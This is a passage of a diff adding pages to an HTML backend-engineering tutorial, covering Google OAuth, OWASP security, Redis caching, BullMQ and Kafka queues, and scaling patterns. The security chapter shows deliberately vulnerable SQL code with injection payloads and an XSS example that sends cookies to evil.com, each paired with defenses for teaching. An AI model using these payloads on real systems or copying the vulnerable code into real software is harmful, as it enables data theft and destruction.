+}, async (accessToken, refreshToken, profile, done) => {
+  // This runs after Google authenticates the user
+  try {
+    const googleId = profile.id;
+    const email = profile.emails[0].value;
+    const name  = profile.displayName;
+    
+    // Find existing user or create new one
+    let user = await db.query('SELECT * FROM users WHERE google_id = $1', [googleId]);
+    
+    if (!user.rows.length) {
+      // First time logging in with Google — create account
+      user = await db.query(
+        'INSERT INTO users (google_id, email, name, avatar) VALUES ($1, $2, $3, $4) RETURNING *',
+        [googleId, email, name, profile.photos[0].value]
+      );
+    }
+    
+    return done(null, user.rows[0]);
+  } catch (err) {
+    return done(err);
+  }
+}));
+
+// ─── Routes ───
+// Step 1: Redirect user to Google
+app.get('/auth/google', passport.authenticate('google'));
+
+// Step 4-5: Handle callback from Google
+app.get('/auth/google/callback',
+  passport.authenticate('google', { session: false, failureRedirect: '/login?error=auth_failed' }),
+  (req, res) => {
+    // Generate your app's JWT for the authenticated user
+    const { accessToken, refreshToken } = generateTokens(req.user);
+    
+    // Redirect to frontend with tokens
+    // Note: in production, use HttpOnly cookies for tokens, not URL params
+    res.redirect(`https://myapp.com/dashboard?token=${accessToken}`);
+  }
+);</code></pre>
+    </div>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>Know the difference between <strong>OAuth 2.0</strong> (authorization framework) and <strong>OpenID Connect</strong> (authentication layer on top of OAuth). JWT questions are universal: "Where do you store JWTs?" → <code>HttpOnly</code> cookies (not localStorage — XSS attack risk). "How do you invalidate a JWT before expiry?" → maintain a token blacklist in Redis, or use short-lived tokens + refresh token rotation. "What's the difference between sessions and JWTs?" → Sessions store state server-side; JWTs are stateless and self-contained.</p>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(4)">← NoSQL & Redis</button>
+    <button class="nav-btn primary" onclick="goTo(6)">Security & OWASP →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 6 — SECURITY
+══════════════════════════════════════════ -->
+<div class="page" id="page-6">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 07</div>
+    <h1 class="page-title">Security & OWASP</h1>
+    <p class="page-desc">Security isn't a feature you add at the end — it's a mindset you bake in from day one. Learn the OWASP Top 10 attack vectors and how to defend against each.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 30 min read</span>
+      <span class="meta-chip">🔴 Critical</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>OWASP Top 10 — The Attack Playbook</h2>
+    <p>OWASP (Open Web Application Security Project) publishes the most critical web security risks. Every backend developer must know these cold.</p>
+
+    <h3>#1 — SQL Injection</h3>
+    <p>User input is interpreted as SQL commands. One of the most devastating and common attacks.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>SQL Injection — attack and defense</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// ──── VULNERABLE CODE ────────────────────────────
+app.get('/users', async (req, res) => {
+  const name = req.query.name;
+  
+  // ❌ NEVER DO THIS — string concatenation with user input
+  const query = `SELECT * FROM users WHERE name = '${name}'`;
+  // If name = "' OR '1'='1", the query becomes:
+  // SELECT * FROM users WHERE name = '' OR '1'='1'
+  // Returns ALL users! The attacker gets your entire user table.
+  
+  // Worse: name = "'; DROP TABLE users; --"
+  // SELECT * FROM users WHERE name = ''; DROP TABLE users; --'
+  // 💀 Your users table is GONE.
+  
+  const result = await pool.query(query);
+});
+
+// ──── SECURE CODE ─────────────────────────────────
+app.get('/users', async (req, res) => {
+  const name = req.query.name;
+  
+  // ✅ Parameterized query — user input is NEVER interpreted as SQL
+  const result = await pool.query(
+    'SELECT * FROM users WHERE name = $1',
+    [name]   // Passed separately — treated as DATA, not code
+  );
+  
+  res.json(result.rows);
+});
+
+// Using an ORM (like Prisma or Sequelize) also protects you:
+const user = await prisma.user.findMany({
+  where: { name: req.query.name }  // Automatically parameterized
+});</code></pre>
+    </div>
+
+    <h3>#2 — Cross-Site Scripting (XSS)</h3>
+    <p>Attacker injects malicious JavaScript into pages viewed by other users. That script can steal cookies, redirect users, or capture keystrokes.</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>XSS prevention</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// ──── THE ATTACK ─────────────────────────────────
+// Attacker posts a comment containing:
+// &lt;script&gt;document.location='https://evil.com/steal?c='+document.cookie&lt;/script&gt;
+// If your app renders this as HTML, every visitor's cookies get stolen.
+
+// ──── BACKEND DEFENSES ───────────────────────────
+
+// 1. Sanitize HTML input on the server (for user-generated content)
+const DOMPurify = require('isomorphic-dompurify');
+
+app.post('/comments', (req, res) => {
+  const rawComment = req.body.content;
+  
+  // Strip any HTML tags or sanitize to safe whitelist
+  const sanitized = DOMPurify.sanitize(rawComment, {
+    ALLOWED_TAGS: ['b', 'i', 'em', 'strong'],  // Only allow safe formatting
+    ALLOWED_ATTR: [],
+  });
+  
+  await db.query('INSERT INTO comments (content) VALUES ($1)', [sanitized]);
+});
+
+// 2. Set Content-Security-Policy headers
+app.use((req, res, next) => {
+  res.setHeader(
+    'Content-Security-Policy',
+    "default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'; img-src 'self' data: https:"
+  );
+  // This tells the browser to only execute scripts from your own domain
+  // Even if an attacker injects a script tag, the browser won't run it
+  next();
+});
+
+// 3. HttpOnly cookies prevent JavaScript from reading tokens
+res.cookie('sessionToken', token, {
+  httpOnly: true,   // JS can't read this cookie → XSS can't steal it
+  secure: true,     // Only sent over HTTPS
+  sameSite: 'strict', // CSRF protection
+  maxAge: 7 * 24 * 60 * 60 * 1000, // 7 days
+});</code></pre>
+    </div>
+
+    <h3>#3 — CSRF (Cross-Site Request Forgery)</h3>
+    <p>A malicious website tricks your browser into making authenticated requests to another site where you're logged in.</p>
+
+    <div class="analogy">
+      <div class="analogy-label">Analogy — Forged Signature</div>
+      <p>You're logged into your bank. You visit evil.com. Evil.com's page has a hidden form that auto-submits to bank.com/transfer?to=hacker&amount=1000. Your browser automatically includes your bank's session cookie. The bank sees a valid authenticated request and transfers the money.</p>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>CSRF protection with tokens</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const csrf = require('csurf');
+
+// ── Method 1: CSRF Tokens (for traditional server-rendered apps) ──
+const csrfProtection = csrf({ cookie: true });
+
+app.get('/form', csrfProtection, (req, res) => {
+  // Include CSRF token in every form
+  res.render('form', { csrfToken: req.csrfToken() });
+  // &lt;input type="hidden" name="_csrf" value="{{csrfToken}}"&gt;
+});
+
+app.post('/transfer', csrfProtection, (req, res) => {
+  // csurf automatically validates the token
+  // If missing or wrong → 403 Forbidden
+});
+
+// ── Method 2: SameSite cookies + CORS (for SPAs with JWT) ──
+// If you use:
+// 1. SameSite: 'strict' on your auth cookie → only sent to same-site requests
+// 2. Proper CORS config → other origins can't read responses
+// 3. Custom request headers (Authorization: Bearer ...) → CSRF can't add custom headers
+// Then CSRF is not a risk for API-based auth.</code></pre>
+    </div>
+
+    <h3>Other Critical Vulnerabilities</h3>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Security best practices collection</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// ── 1. Use Helmet.js — sets 15+ security headers automatically ──
+const helmet = require('helmet');
+app.use(helmet());
+// Sets: X-Content-Type-Options, X-Frame-Options, HSTS,
+// Referrer-Policy, Content-Security-Policy, etc.
+
+// ── 2. Rate Limiting — prevent brute force attacks ──
+const rateLimit = require('express-rate-limit');
+
+// Strict limit for auth endpoints
+const authLimiter = rateLimit({
+  windowMs: 15 * 60 * 1000,  // 15 minutes
+  max: 10,                     // Only 10 login attempts per 15 min per IP
+  message: { error: 'Too many login attempts. Try again in 15 minutes.' },
+  standardHeaders: true,
+  legacyHeaders: false,
+});
+
+app.use('/auth', authLimiter);
+
+// General API rate limit
+app.use('/api', rateLimit({ windowMs: 60000, max: 100 }));
+
+// ── 3. Input Validation ──
+const { body, validationResult } = require('express-validator');
+
+app.post('/users',
+  body('email').isEmail().normalizeEmail(),
+  body('password').isLength({ min: 8 }).matches(/\d/),  // Must have a number
+  body('name').trim().isLength({ min: 2, max: 50 }).escape(),
+  (req, res) => {
+    const errors = validationResult(req);
+    if (!errors.isEmpty()) {
+      return res.status(400).json({ errors: errors.array() });
+    }
+    // Now safe to use req.body
+  }
+);
+
+// ── 4. Don't expose stack traces in production ──
+app.use((err, req, res, next) => {
+  console.error(err);
+  
+  res.status(err.status || 500).json({
+    error: process.env.NODE_ENV === 'production' 
+      ? 'Internal server error'    // Don't leak internal details
+      : err.message,               // Helpful in development
+  });
+});
+
+// ── 5. Secure file uploads ──
+const multer = require('multer');
+const path = require('path');
+
+const upload = multer({
+  limits: { fileSize: 5 * 1024 * 1024 },  // 5MB limit
+  fileFilter: (req, file, cb) => {
+    const allowed = ['.jpg', '.jpeg', '.png', '.pdf'];
+    const ext = path.extname(file.originalname).toLowerCase();
+    
+    if (!allowed.includes(ext)) {
+      return cb(new Error('Invalid file type'), false);
+    }
+    cb(null, true);
+  },
+  storage: multer.memoryStorage(), // Process in memory, don't trust the filename
+});
+
+// ── 6. Environment variable security ──
+// NEVER hardcode secrets
+// ❌ const secret = 'my-secret-key-123';
+// ✅ const secret = process.env.JWT_SECRET;
+
+// Use a .env file locally (add .env to .gitignore!)
+// Use proper secrets management in production (AWS Secrets Manager, Vault, etc.)</code></pre>
+    </div>
+
+    <h2>Security Headers Cheat Sheet</h2>
+    <table>
+      <thead>
+        <tr><th>Header</th><th>What it does</th></tr>
+      </thead>
+      <tbody>
+        <tr><td><code>Strict-Transport-Security</code></td><td>Forces HTTPS for future requests (HSTS). Prevents SSL stripping.</td></tr>
+        <tr><td><code>Content-Security-Policy</code></td><td>Restricts what resources can load. Prevents XSS.</td></tr>
+        <tr><td><code>X-Content-Type-Options: nosniff</code></td><td>Prevents MIME-type sniffing. Browser respects Content-Type.</td></tr>
+        <tr><td><code>X-Frame-Options: DENY</code></td><td>Prevents clickjacking via iframes.</td></tr>
+        <tr><td><code>Referrer-Policy</code></td><td>Controls what URL is sent in the Referer header.</td></tr>
+        <tr><td><code>Permissions-Policy</code></td><td>Disables browser features you don't use (camera, microphone, etc.).</td></tr>
+      </tbody>
+    </table>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>Interviewers often ask: "How would you secure a REST API?" A great answer covers: <strong>HTTPS everywhere</strong>, <strong>parameterized queries</strong>, <strong>input validation</strong>, <strong>rate limiting</strong>, <strong>proper auth</strong> (tokens in HttpOnly cookies), <strong>security headers</strong> (Helmet), <strong>least privilege principle</strong> (users only get access they need), <strong>audit logging</strong>, and <strong>dependency scanning</strong> (npm audit). Bonus: mention OWASP by name — it signals security awareness.</p>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(5)">← Auth & JWT</button>
+    <button class="nav-btn primary" onclick="goTo(7)">Caching & Queues →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 7 — CACHING & QUEUES
+══════════════════════════════════════════ -->
+<div class="page" id="page-7">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 08</div>
+    <h1 class="page-title">Caching & Message Queues</h1>
+    <p class="page-desc">Caching makes slow things fast. Message queues make brittle things resilient. Together, they're the backbone of any high-performance, scalable backend.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 25 min read</span>
+      <span class="meta-chip">🔶 Intermediate</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>Caching — Making Things Fast</h2>
+
+    <div class="analogy">
+      <div class="analogy-label">Analogy — The Chef's Mise en Place</div>
+      <p>A great chef doesn't chop onions for every dish during service. They prep everything before service starts and keep it at the station. Caching is your server's mise en place — precomputed results kept close and ready.</p>
+    </div>
+
+    <h3>Caching Strategies</h3>
+
+    <table>
+      <thead>
+        <tr><th>Strategy</th><th>How it works</th><th>Best for</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><strong>Cache-Aside</strong></td>
+          <td>App checks cache → miss → hit DB → store in cache → return</td>
+          <td>Read-heavy workloads, general use</td>
+        </tr>
+        <tr>
+          <td><strong>Write-Through</strong></td>
+          <td>Write to cache AND DB simultaneously on every write</td>
+          <td>Read-after-write consistency critical</td>
+        </tr>
+        <tr>
+          <td><strong>Write-Behind (Write-Back)</strong></td>
+          <td>Write to cache only, async flush to DB later</td>
+          <td>Very write-heavy, can tolerate some data loss</td>
+        </tr>
+        <tr>
+          <td><strong>Read-Through</strong></td>
+          <td>Cache handles DB reads automatically on miss</td>
+          <td>Abstracted cache layer</td>
+        </tr>
+        <tr>
+          <td><strong>Refresh-Ahead</strong></td>
+          <td>Proactively refresh cache before it expires</td>
+          <td>Predictable access patterns</td>
+        </tr>
+      </tbody>
+    </table>
+
+    <h3>Cache Eviction Policies</h3>
+    <ul>
+      <li><strong>LRU (Least Recently Used)</strong> — evict what hasn't been used longest. Most common in Redis.</li>
+      <li><strong>LFU (Least Frequently Used)</strong> — evict what's accessed least often. Better for skewed access patterns.</li>
+      <li><strong>TTL (Time-To-Live)</strong> — evict after a fixed time. Simple, prevents stale data buildup.</li>
+      <li><strong>FIFO</strong> — evict oldest entries first. Rarely used alone.</li>
+    </ul>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Production caching layer with Redis</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// cache.js — reusable caching utility
+class Cache {
+  constructor(redisClient) {
+    this.redis = redisClient;
+  }
+  
+  // Get or compute — the cache-aside pattern
+  async getOrSet(key, fetchFn, ttlSeconds = 300) {
+    try {
+      const cached = await this.redis.get(key);
+      if (cached) return JSON.parse(cached);
+      
+      const fresh = await fetchFn();
+      if (fresh !== null && fresh !== undefined) {
+        await this.redis.setEx(key, ttlSeconds, JSON.stringify(fresh));
+      }
+      return fresh;
+    } catch (err) {
+      // Cache failure should never break the app — fall through to fetchFn
+      console.error('Cache error:', err);
+      return fetchFn();
+    }
+  }
+  
+  async invalidate(pattern) {
+    const keys = await this.redis.keys(pattern);
+    if (keys.length) await this.redis.del(keys);
+  }
+  
+  async invalidateMany(...keys) {
+    if (keys.length) await this.redis.del(keys);
+  }
+}
+
+// ─── Usage ───
+const cache = new Cache(redisClient);
+
+app.get('/products', async (req, res) => {
+  const { category, page = 1 } = req.query;
+  const cacheKey = `products:${category || 'all'}:page:${page}`;
+  
+  const products = await cache.getOrSet(
+    cacheKey,
+    () => db.query('SELECT * FROM products WHERE ...'), // Only runs on cache miss
+    600  // Cache for 10 minutes
+  );
+  
+  res.json({ data: products });
+});
+
+// Invalidate when products change
+app.post('/products', async (req, res) => {
+  const product = await db.createProduct(req.body);
+  await cache.invalidate('products:*');  // Clear all product cache pages
+  res.status(201).json({ data: product });
+});
+
+// ─── Fragment / Computed caching ───
+app.get('/dashboard', async (req, res) => {
+  const userId = req.user.id;
+  
+  // Cache different parts separately — they have different staleness needs
+  const [stats, recentOrders, recommendations] = await Promise.all([
+    cache.getOrSet(`user:${userId}:stats`, () => computeUserStats(userId), 3600),
+    cache.getOrSet(`user:${userId}:orders:recent`, () => getRecentOrders(userId), 60),
+    cache.getOrSet(`user:${userId}:recs`, () => getRecommendations(userId), 86400),
+  ]);
+  
+  res.json({ stats, recentOrders, recommendations });
+});</code></pre>
+    </div>
+
+    <h2>Message Queues — Async Processing</h2>
+
+    <p>Some tasks are too slow or too risky to do in-line during an HTTP request. Message queues let you defer work to background workers.</p>
+
+    <div class="card-grid">
+      <div class="card">
+        <div class="card-icon">📧</div>
+        <div class="card-title">Email Sending</div>
+        <div class="card-body">Don't make the user wait 2 seconds for email delivery. Queue it, respond instantly, send in background.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🖼️</div>
+        <div class="card-title">Image Processing</div>
+        <div class="card-body">Resizing and compressing uploaded images can take seconds. Queue it, process async.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">📊</div>
+        <div class="card-title">Analytics Events</div>
+        <div class="card-body">User events shouldn't slow down the API. Fire and forget to a queue, process in batch.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🔔</div>
+        <div class="card-title">Notifications</div>
+        <div class="card-body">Push notifications, webhooks to subscribers. Process reliably in background with retries.</div>
+      </div>
+    </div>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>BullMQ — production job queue with Redis</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const { Queue, Worker } = require('bullmq');
+const connection = { host: 'localhost', port: 6379 };
+
+// ─── Define Queues ───
+const emailQueue = new Queue('emails', { connection });
+const imageQueue = new Queue('images', { connection });
+
+// ─── Add jobs (from your API handlers) ───
+app.post('/auth/register', async (req, res) => {
+  const user = await createUser(req.body);
+  
+  // Immediately respond to client
+  res.status(201).json({ data: user });
+  
+  // Queue welcome email — don't block the response
+  await emailQueue.add('welcome', {
+    to: user.email,
+    name: user.name,
+    userId: user.id,
+  }, {
+    attempts: 3,               // Retry up to 3 times on failure
+    backoff: { type: 'exponential', delay: 2000 },  // Wait 2s, 4s, 8s
+    removeOnComplete: 100,     // Keep last 100 completed jobs
+    removeOnFail: 500,         // Keep last 500 failed jobs for debugging
+  });
+});
+
+// ─── Workers (separate process, can scale independently) ───
+const emailWorker = new Worker('emails', async (job) => {
+  console.log(`Processing email job ${job.id}:`, job.name);
+  
+  switch (job.name) {
+    case 'welcome':
+      await sendWelcomeEmail(job.data);
+      break;
+    case 'password-reset':
+      await sendPasswordResetEmail(job.data);
+      break;
+    case 'order-confirmation':
+      await sendOrderConfirmationEmail(job.data);
+      break;
+  }
+  
+  console.log(`Email job ${job.id} completed`);
+  return { sent: true, timestamp: Date.now() };
+  
+}, { connection, concurrency: 5 }); // Process 5 jobs simultaneously
+
+emailWorker.on('completed', (job, result) => {
+  console.log(`Job ${job.id} done:`, result);
+});
+
+emailWorker.on('failed', (job, err) => {
+  console.error(`Job ${job.id} failed:`, err.message);
+  // Alert on repeated failures — send to Sentry, PagerDuty, etc.
+});
+
+// ─── Scheduled / Recurring jobs ───
+const reportQueue = new Queue('reports', { connection });
+
+// Generate daily analytics report at 2am
+await reportQueue.add(
+  'daily-report',
+  { type: 'user-activity' },
+  {
+    repeat: { cron: '0 2 * * *' },  // 2:00 AM daily
+  }
+);</code></pre>
+    </div>
+
+    <h2>Apache Kafka — Event Streaming at Scale</h2>
+    <p>Kafka isn't just a queue — it's an <strong>event log</strong>. Events are persisted, replayable, and multiple consumers can independently read the same events. Used by LinkedIn, Uber, and Netflix for millions of events per second.</p>
+
+    <div class="flow-diagram">
+      <div style="margin-bottom:12px; font-size:12px; color:var(--text-dim); text-transform:uppercase;">Kafka Architecture</div>
+      <div class="flow-row">
+        <div class="flow-box accent">Producer<br><small style="font-size:11px">API Server</small></div>
+        <div class="flow-arrow">──▶</div>
+        <div class="flow-box blue">Kafka Topic<br><small style="font-size:11px">"user-events"</small></div>
+        <div class="flow-arrow">──▶</div>
+        <div class="flow-box green">Consumer A<br><small style="font-size:11px">Analytics Service</small></div>
+      </div>
+      <div class="flow-row" style="margin-top:4px">
+        <div style="width:200px"></div>
+        <div style="width:60px"></div>
+        <div class="flow-box" style="width:180px; visibility:hidden">spacer</div>
+        <div class="flow-arrow">└─▶</div>
+        <div class="flow-box purple">Consumer B<br><small style="font-size:11px">Notification Service</small></div>
+      </div>
+      <div style="margin-top:12px; font-size:12px; color:var(--text-dim)">Each consumer has its own offset — reads events independently at its own pace</div>
+    </div>
+
+    <div class="interview-tip">
+      <div class="interview-label">🎯 Interview Insight</div>
+      <p>Know when to use <strong>Redis Queue (BullMQ)</strong> vs <strong>Kafka</strong>: Redis queues for task processing (one consumer, job is "done" once processed). Kafka for event streaming (multiple consumers, events are replayed/retained). Common question: "How would you handle sending 10,000 emails when a marketing campaign launches?" → Queue jobs with rate limiting. "What happens if your job queue worker crashes?" → Jobs stay in queue, worker restarts, processes them (at-least-once delivery). Handle duplicates with idempotency keys.</p>
+    </div>
+
+  </div>
+
+  <div class="page-nav">
+    <button class="nav-btn" onclick="goTo(6)">← Security & OWASP</button>
+    <button class="nav-btn primary" onclick="goTo(8)">Scaling & Architecture →</button>
+  </div>
+</div>
+
+
+<!-- ══════════════════════════════════════════
+     PAGE 8 — SCALING & ARCHITECTURE
+══════════════════════════════════════════ -->
+<div class="page" id="page-8">
+  <div class="page-hero">
+    <div class="chapter-tag">Chapter 09</div>
+    <h1 class="page-title">Scaling & Architecture</h1>
+    <p class="page-desc">How does a system go from handling 100 users to 100 million? This chapter is what separates engineers who can build things from engineers who can build things that <em>last</em>.</p>
+    <div class="page-meta">
+      <span class="meta-chip">⏱ 35 min read</span>
+      <span class="meta-chip">🔴 Advanced</span>
+    </div>
+  </div>
+
+  <div class="content-body">
+
+    <h2>Monolith vs Microservices</h2>
+
+    <div class="compare">
+      <div class="compare-col">
+        <div class="compare-title" style="color:var(--blue)">🏠 Monolith</div>
+        <ul class="compare-list">
+          <li>One codebase, one deployable</li>
+          <li>Simple to develop, test, deploy</li>
+          <li>Easy debugging (one log stream)</li>
+          <li>Scales as a unit (waste resources)</li>
+          <li>Gets hard to change as it grows</li>
+          <li><strong>Best for:</strong> startups, MVPs, small teams</li>
+        </ul>
+      </div>
+      <div class="compare-col">
+        <div class="compare-title" style="color:var(--purple)">🔬 Microservices</div>
+        <ul class="compare-list">
+          <li>Many small services, independent deploys</li>
+          <li>Scale each service independently</li>
+          <li>Different teams own different services</li>
+          <li>Complex: networking, distributed tracing</li>
+          <li>Requires DevOps maturity</li>
+          <li><strong>Best for:</strong> large teams, proven product, scale needs</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="callout tip">
+      <div class="callout-title">✅ Amazon's Rule of Thumb</div>
+      Start with a monolith. Extract a service only when you have a clear scaling problem or team ownership problem. Most companies microservice too early and pay a huge complexity cost.
+    </div>
+
+    <h2>Horizontal vs Vertical Scaling</h2>
+
+    <table>
+      <thead>
+        <tr><th></th><th>Vertical Scaling (Scale Up)</th><th>Horizontal Scaling (Scale Out)</th></tr>
+      </thead>
+      <tbody>
+        <tr><td><strong>Approach</strong></td><td>Bigger server (more CPU, RAM)</td><td>More servers</td></tr>
+        <tr><td><strong>Limit</strong></td><td>Hardware ceiling (you can't infinitely upgrade)</td><td>Theoretically unlimited</td></tr>
+        <tr><td><strong>Cost</strong></td><td>Expensive, non-linear pricing</td><td>Cheaper commodity hardware</td></tr>
+        <tr><td><strong>Complexity</strong></td><td>Simple — still one server</td><td>Needs load balancer, shared state</td></tr>
+        <tr><td><strong>Downtime</strong></td><td>Usually requires restart</td><td>Rolling deploys, no downtime</td></tr>
+        <tr><td><strong>Use when</strong></td><td>Quick fix, DB servers (DB is hard to horizontally scale)</td><td>Stateless API servers</td></tr>
+      </tbody>
+    </table>
+
+    <h2>Load Balancing</h2>
+    <p>A load balancer sits in front of multiple server instances and distributes traffic between them.</p>
+
+    <div class="flow-diagram">
+      <div class="flow-row">
+        <div class="flow-box accent">10,000 users</div>
+        <div class="flow-arrow">──▶</div>
+        <div class="flow-box blue">Load Balancer<br><small style="font-size:11px">nginx / AWS ALB</small></div>
+        <div class="flow-arrow">──▶</div>
+        <div>
+          <div class="flow-box green" style="margin:4px 0">API Server 1</div>
+          <div class="flow-box green" style="margin:4px 0">API Server 2</div>
+          <div class="flow-box green" style="margin:4px 0">API Server 3</div>
+        </div>
+        <div class="flow-arrow">──▶</div>
+        <div class="flow-box blue">Shared DB<br>+ Redis</div>
+      </div>
+    </div>
+
+    <h4>Load Balancing Algorithms</h4>
+    <ul>
+      <li><strong>Round Robin</strong> — Request 1 → Server 1, Request 2 → Server 2, etc. Simple, works well if servers are equal.</li>
+      <li><strong>Least Connections</strong> — Send to server with fewest active connections. Good for variable-length requests.</li>
+      <li><strong>IP Hash</strong> — Same client always hits same server. Useful for stateful apps (but you should be stateless!).</li>
+      <li><strong>Weighted</strong> — Powerful servers get more traffic. Good for mixed hardware.</li>
+    </ul>
+
+    <h2>Database Scaling Patterns</h2>
+
+    <h3>Read Replicas</h3>
+    <p>One primary DB handles writes. Multiple replicas handle reads (which are typically 80-90% of traffic). Replicas lag slightly behind (eventual consistency).</p>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Primary/Replica database routing</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">const { Pool } = require('pg');
+
+// Primary — handles writes
+const primaryPool = new Pool({ connectionString: process.env.DB_PRIMARY_URL });
+
+// Replicas — handle reads (multiple replicas for more scale)
+const replicaPools = [
+  new Pool({ connectionString: process.env.DB_REPLICA_1_URL }),
+  new Pool({ connectionString: process.env.DB_REPLICA_2_URL }),
+];
+
+let replicaIndex = 0;
+
+function getReadPool() {
+  // Round-robin across replicas
+  const pool = replicaPools[replicaIndex % replicaPools.length];
+  replicaIndex++;
+  return pool;
+}
+
+async function query(sql, params, { write = false } = {}) {
+  const pool = write ? primaryPool : getReadPool();
+  return pool.query(sql, params);
+}
+
+// Usage — automatically routes to right DB
+const users = await query('SELECT * FROM users', [], { write: false }); // reads → replica
+await query('INSERT INTO users ...', [...], { write: true });           // write → primary</code></pre>
+    </div>
+
+    <h3>Database Sharding</h3>
+    <p>Splitting data across multiple databases by a shard key. User IDs 1-1M in DB1, 1M-2M in DB2. Massive scale, but complex — cross-shard queries are painful.</p>
+
+    <h2>CDN — Content Delivery Networks</h2>
+    <p>A CDN is a globally distributed network of edge servers. Instead of all traffic hitting your origin server in Virginia, users get served from the nearest edge location.</p>
+
+    <div class="card-grid">
+      <div class="card">
+        <div class="card-icon">🗺️</div>
+        <div class="card-title">Latency Reduction</div>
+        <div class="card-body">User in Tokyo gets content from a Tokyo edge server, not your server in US-East. 200ms → 5ms.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">🛡️</div>
+        <div class="card-title">DDoS Protection</div>
+        <div class="card-body">CDN absorbs massive traffic spikes. Attackers hit edge nodes, not your origin.</div>
+      </div>
+      <div class="card">
+        <div class="card-icon">💰</div>
+        <div class="card-title">Bandwidth Savings</div>
+        <div class="card-body">Cached requests at edge never reach your origin. Massive bandwidth cost reduction.</div>
+      </div>
+    </div>
+
+    <h2>Microservices Communication Patterns</h2>
+
+    <div class="code-wrap">
+      <div class="code-header">
+        <div class="code-title"><span class="lang-badge">JavaScript</span>Service-to-service communication patterns</div>
+        <button class="copy-btn" onclick="copyCode(this)">Copy</button>
+      </div>
+      <pre><code class="language-javascript">// ── Pattern 1: Synchronous REST calls (simple, but creates coupling) ──
+// Order Service calling User Service
+async function getUserDetails(userId) {
+  const response = await fetch(`http://user-service:3001/users/${userId}`, {
+    headers: { 'X-Service-Auth': process.env.SERVICE_TOKEN },
+    signal: AbortSignal.timeout(5000),  // 5 second timeout!
+  });
+  
+  if (!response.ok) throw new Error(`User service error: ${response.status}`);
+  return response.json();
+}
+
+// ── Pattern 2: Circuit Breaker (prevents cascade failures) ──
+class CircuitBreaker {
+  constructor(fn, { threshold = 5, timeout = 60000 } = {}) {
+    this.fn = fn;
+    this.threshold = threshold;  // Failures before opening circuit
+    this.timeout = timeout;      // How long to wait before trying again
+    this.failures = 0;
+    this.state = 'CLOSED';       // CLOSED = normal, OPEN = failing, HALF-OPEN = testing
+    this.nextAttempt = Date.now();
+  }
+  
+  async call(...args) {
+    if (this.state === 'OPEN') {
+      if (Date.now() < this.nextAttempt) {
+        throw new Error('Circuit is OPEN — service unavailable');
+      }
+      this.state = 'HALF-OPEN';
+    }
+    
+    try {
+      const result = await this.fn(...args);
+      this.onSuccess();
+      return result;
+    } catch (err) {
+      this.onFailure();
+      throw err;
+    }
+  }
+  
+  onSuccess() {
+    this.failures = 0;
+    this.state = 'CLOSED';
+  }
+  
+  onFailure() {
+    this.failures++;
+    if (this.failures >= this.threshold) {
+      this.state = 'OPEN';
+      this.nextAttempt = Date.now() + this.timeout;
+      console.error(`Circuit OPENED — ${this.failures} consecutive failures`);
+    }
+  }
+}
+
+const getUserBreaker = new CircuitBreaker(getUserDetails);
+
+// Usage: if user-service is down, circuit opens after 5 failures,
+// preventing cascade of slow/failed requests
+const user = await getUserBreaker.call(userId);
+
+// ── Pattern 3: Async via message queue (loose coupling, resilient) ──
+// Instead of Order Service calling Notification Service directly:
+await queue.add('order-created', {
+  orderId: order.id,
+  userId: order.userId,
+  total: order.total,
+});
+// Notification Service independently consumes this event
+// If Notification Service is down, message waits in queue — no data loss</code></pre>
+    </div>
+
+    <h2>The 12-Factor App</h2>
+    <p>A methodology for building scalable, maintainable SaaS apps. Know these principles for interviews:</p>
+
+    <table>
+      <thead>
+        <tr><th>#</th><th>Factor</th><th>In Practice</th></tr>
+      </thead>
+      <tbody>
+        <tr><td>1</td><td>Codebase</td><td>One repo, many deploys (dev/staging/prod)</td></tr>
+        <tr><td>2</td><td>Dependencies</td><td>Declare all deps in package.json, never rely on system packages</td></tr>
+        <tr><td>3</td><td>Config</td><td>Env vars for all config — no hardcoded secrets or URLs</td></tr>
